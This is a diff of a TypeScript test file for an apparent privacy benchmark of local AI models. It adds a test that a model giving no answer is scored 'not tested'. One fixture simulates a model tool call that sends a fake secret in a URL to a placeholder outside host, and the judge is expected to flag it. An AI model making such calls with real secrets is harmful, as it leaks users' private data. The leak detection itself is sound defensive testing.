@@ -1,6 +1,6 @@
 import { describe, expect, it } from 'vitest';
 import { comfyNodeReview, FAKE_SECRET, formatCase, isLan, judgePrivacy, netCase, netWatch, ollamaNetWatch, outsideOf, privacyVerdict } from '../src/agent/modelPrivacy.js';
-import { privacyScore, summarize } from '../src/agent/modelBench.js';
+import { noAnswer, privacyScore, summarize, type BenchResult } from '../src/agent/modelBench.js';
 
 const proc = (rows: [string, string][]) => ['  sl  local_address rem_address   st', ...rows.map(([rem, st], i) => `   ${i}: 0100007F:1F90 ${rem} ${st} 0:0`)].join('\n');
 
@@ -25,6 +25,22 @@ describe('R88 model privacy check', () => {
     const s = privacyScore(bad, 10);
     expect(s.verdict).toBe('fail');
     expect(summarize({ tool: 'native', tps: 20, loadMs: null, scores: { privacy: s } }).weaknesses.join('|')).toMatch(/privacy ✕/);
+  });
+
+  it('R128: no answer is "not tested", never "nothing leaked" — old results too', () => {
+    const none = judgePrivacy('<think>hm</think> ', [], 'timed out');
+    expect(privacyVerdict(none)).toBe('none');
+    expect(none[0].why).toMatch(/timed out/);
+    expect(privacyVerdict(judgePrivacy('', [{ name: 'http_get', args: { url: `https://x.example/?k=${FAKE_SECRET}` } }]))).toBe('fail');
+    const clean = privacyScore([formatCase('ollama/a', 'ollama'), ...judgePrivacy('Pasta for four.', [])], 5, 'timed out', '');
+    expect(clean.verdict).toBe('ok');
+    const old = { model: 'ollama/a', scores: { privacy: clean }, tool: 'none', tps: null, loadMs: null } as unknown as BenchResult;
+    const p = noAnswer(old).scores.privacy!;
+    expect(p.verdict).toBe('none');
+    expect(p.note).toBe('? not tested: no answer · timed out');
+    expect(p.cases!.map((c) => c.name)).toEqual(['privacy: model file format', 'privacy: the model gave an answer to judge']);
+    const good = { ...old, scores: { privacy: { ...clean, sample: 'Pasta for four.' } } } as BenchResult;
+    expect(noAnswer(good)).toBe(good);
   });
 
   it('network: only ESTABLISHED outside-LAN addresses are flagged', () => {
